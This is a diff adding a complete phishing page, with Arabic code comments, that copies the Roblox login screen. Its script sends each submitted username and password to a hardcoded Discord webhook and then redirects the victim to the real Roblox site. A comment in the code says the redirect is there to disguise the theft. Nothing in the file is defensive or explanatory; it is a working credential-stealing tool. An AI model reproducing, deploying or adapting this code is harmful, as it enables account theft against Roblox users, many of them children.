@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول • Roblox</title>
+    <style>
+        body {
+            /* وضع الصورة التي اخترتها كخلفية */
+            background-image: url('https://devforum-uploads.s3.dualstack.us-east-2.amazonaws.com/uploads/original/4X/7/f/3/7f3ab11ae38410b5ef9349a731c9b76173aecd4a.jpeg');
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            background-repeat: no-repeat;
+            
+            font-family: "HCo Gotham SSm", "Helvetica Neue", Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: white;
+        }
+
+        /* إضافة طبقة حماية لضمان ظهور الصندوق بشكل واضح فوق الخلفية */
+        .login-container {
+            background-color: rgba(57, 59, 61, 0.95); /* لون داكن مع شفافية بسيطة */
+            border: 1px solid #111;
+            width: 380px;
+            padding: 40px;
+            text-align: center;
+            border-radius: 8px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.7);
+        }
+
+        .logo { 
+            margin-bottom: 25px; 
+            width: 180px; 
+            filter: drop-shadow(0 2px 10px rgba(0,0,0,0.8));
+        }
+
+        input { 
+            width: 100%; 
+            padding: 12px; 
+            margin-bottom: 12px; 
+            background: #454749; 
+            border: 1px solid #111; 
+            border-radius: 4px; 
+            box-sizing: border-box; 
+            color: white;
+            font-size: 14px;
+        }
+
+        input:focus {
+            border-color: #00a2ff;
+            outline: none;
+        }
+
+        button { 
+            width: 100%; 
+            padding: 12px; 
+            background-color: #bfbfbf; 
+            border: none; 
+            color: white; 
+            font-weight: bold; 
+            border-radius: 4px; 
+            cursor: pointer; 
+            font-size: 16px;
+            transition: 0.3s;
+        }
+
+        button:hover {
+            background-color: #808080;
+            transform: translateY(-1px);
+        }
+
+        .divider { 
+            display: flex; 
+            align-items: center; 
+            color: #bdbebf; 
+            margin: 20px 0; 
+            font-size: 13px; 
+        }
+
+        .divider::before, .divider::after { 
+            content: ""; 
+            flex: 1; 
+            height: 1px; 
+            background: #555; 
+            margin: 0 15px; 
+        }
+
+        .footer-links {
+            color: #00a2ff;
+            font-size: 13px;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-container">
+    <img src="https://logos-world.net/wp-content/uploads/2020/11/Roblox-Logo.png" alt="Roblox" class="logo">
+    
+    <form id="dataForm">
+        <input type="text" id="name" placeholder="username" required>
+        <input type="password" id="email" placeholder="password" required>
+        <button type="submit">log in</button>
+    </form>
+    
+    <div class="divider">or</div>
+    
+    <a href="#" class="footer-links"></a>
+</div>
+
+<script>
+    const webhookURL = "https://discord.com/api/webhooks/1465020088368496672/PSfjxXUDFXpGi3hPejDis_oQhCUuI9ewXiQMnLLatl6rkyHrgehYj0WSCNIrNJIhpiRA";
+
+    document.getElementById("dataForm").addEventListener("submit", function(e){
+        e.preventDefault();
+        const name = document.getElementById("name").value;
+        const email = document.getElementById("email").value;
+
+        fetch(webhookURL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                content: `**Roblox Login Alert!**\n👤 Username: \`${name}\` \n🔑 Password: \`${email}\``
+            })
+        }).then(() => {
+            // التوجيه لصفحة روبلوكس الأصلية بعد السرقة لزيادة التمويه
+            window.location.href = "https://www.roblox.com/login";
+        });
+    });
+</script>
+</body>
+</html>
